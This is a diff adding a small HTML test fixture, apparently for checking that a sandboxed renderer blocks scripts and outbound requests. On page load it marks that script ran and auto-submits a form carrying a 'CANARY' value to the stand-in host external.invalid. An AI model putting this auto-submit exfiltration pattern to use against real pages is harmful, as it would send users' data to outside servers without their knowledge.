@@ -1,0 +1,7 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>敵対的HTML（フォーム）</title></head>
+<body>
+<script>window.__results = { ran: true };</script>
+<form id="f" method="post" action="http://external.invalid/form"><input name="x" value="CANARY"></form>
+<script>document.getElementById("f").submit();</script>
+</body></html>
